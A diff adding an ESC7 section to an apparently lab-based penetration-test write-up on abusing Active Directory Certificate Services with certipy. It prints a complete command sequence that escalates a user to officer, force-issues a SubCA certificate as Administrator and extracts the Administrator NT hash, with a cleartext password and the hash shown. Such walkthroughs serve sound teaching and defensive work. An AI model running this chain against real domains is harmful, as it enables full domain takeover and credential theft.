@@ -397,6 +397,90 @@ privilege escalation or full domain compromise.
 
 ## Exploiting ESC7 AD CS.
 
+- This vulnerability depends on 2 AD CS permissions:
+    - `Manage Certificates`: This permission allows a principal to remotely approve, deny, or issue a certificate request, specifically from default certificate templates like `SubCA`, which require manager approval. An attacker with this right can approve their own fraudulent requests.
+    - `Manage CA`: Grants administrative control over CA settings. It enables an attacker to toggle dangerous flags within a certificate, enabling them to request certificates on behalf of highly privileged domain accounts.
+    - An attacker usually starting out with `Manage CA` role only, will modify the CA settings to grant their own account `ManageCertificates` role.
+- The exploitation procedure is as follows:
+    - Attacker identifies an AD user or computer object with `Manage CA` or `ManageCertificates` permissions on the CA (with a tool like `certipy-ad`).
+    - Attacker requests a certificate from the `SubCA` template.
+    - Using the `ManageCertificates` permission, attacker auto approves their request, allowing them to download a valid certificate for a highly privileged account.
+    - Attacker authenticates using the valid certificate and extracts the NT hash of the account of the certificate.
+    - This happens without any changes to the AD domain and without standard signs of compromising credentials.
+- We appoint `emma.shutova` the role of an officer CA (Certificate Manager). This gives her the `ManageCertificates` role in case she only has the `ManageCA` role.
+
+```
+certipy ca -ca 'standoff-CARBON-CA-2' -u emma.shutova -p '89-news-MOSCOW-wire-13' -add-officer emma.shutova -dc-ip 10.124.249.4
+```
+
+![Giving ManageCertificates role to emma.shutova](./14.png)
+
+- Enabled CA templates on the target were listed.
+
+```
+certipy ca -ca 'standoff-CARBON-CA-2' -u emma.shutova -p '89-news-MOSCOW-wire-13' -list-templates -dc-ip 10.124.249.4
+```
+
+![List enabled CA templates](./15.png)
+
+- A certificate template in AD CS is a blueprint for creating digital certificates. It contains rules, permissions and security settings for issuing certificates which clients can reuse to build certificates instead of building them from scratch each time.
+- The `SubCA` template is a frequent target for Domain privilege escalation techniques, it is a default built-in certificate template in AD CS. It is intended for administrators to issue certificates to subordinate (intermediate) CAs, to build multi-tier PKI hierarchy.
+- It is a target because it has **Universal Authentication**, since it acts as an intermediate CA, an attacker who obtains a certificate signed by the `SubCA` template can use it to forge client authentication certificates for any user in the domain (including Domain Administrators).
+- Enabling a certificate template on a CA means publishing it from the database so that users can begin issuing certificates out of it. To do this with `certipy`, the user must have `Manage CA` permission over the CA (`ESC7`)
+
+```
+certipy ca -ca 'standoff-CARBON-CA-2' -u emma.shutova -p '89-news-MOSCOW-wire-13' -enable-template SubCA -dc-ip 10.124.249.4
+```
+
+![Enabled SubCA template](./16.png)
+
+- The next step was to request a certifcate on behalf of the Administrator user.
+
+```
+certipy req -ca 'standoff-CARBON-CA-2' -u emma.shutova -p '89-news-MOSCOW-wire-13' -template SubCA -dc-ip 10.124.249.4 -upn Administrator
+```
+
+```
+[*] Requesting certificate via RPC
+[*] Request ID is 89
+[-] Got error while requesting certificate: code: 0x80094012 - CERTSRV_E_TEMPLATE_DENIED - The permissions on the certificate template do not allow the current user to enroll for this type of certificate.
+Would you like to save the private key? (y/N): y
+[*] Saving private key to '89.key'
+[*] Wrote private key to '89.key'
+[-] Failed to request certificate
+```
+
+- The error `CERTSRV_E_TEMPLATE_DENIED` was obtained, indicating we don't have standard Enroll permissions on the `SubCA` template, because only groups like Domain Admins usually have enrollment rights for `SubCA`. The CA automatically rejects the direct request.
+- However, the **Request ID: 89** was successfully generated, and the private key `89.key` saved. The next step was to use the `ManageCertificates` permission to force the approval of the denied request.
+- The request was approved using the following command, and a certificate was issued.
+
+```
+certipy ca -ca 'standoff-CARBON-CA-2' -u emma.shutova -p '89-news-MOSCOW-wire-13' -issue-request 89 -dc-ip 10.124.249.4
+```
+
+![Approving certificate request](./17.png)
+
+- The issued certificate was retrieved through its ID.
+
+```
+certipy req -ca 'standoff-CARBON-CA-2' -u emma.shutova -p '89-news-MOSCOW-wire-13' -dc-ip 10.124.249.4 -retrieve 89
+```
+
+![retrieving issued certificate following approval](./18.png)
+
+- The Administrator hash was subsequently extracted from the certificate. The command below performs certificate-based authentication to obtain Kerberos tickets, NT hashes or establish LDAP connection.
+
+```
+certipy auth -pfx administrator.pfx -domain standoff.stf -dc-ip 10.124.249.4
+```
+
+![Extract administrator hash from certificate](./19.png)
+
+```
+aad3b435b51404eeaad3b435b51404ee:2025795511c87497c788b762fe6321ac
+```
+
+
 ## Obtain remote access
 
 ## Ref
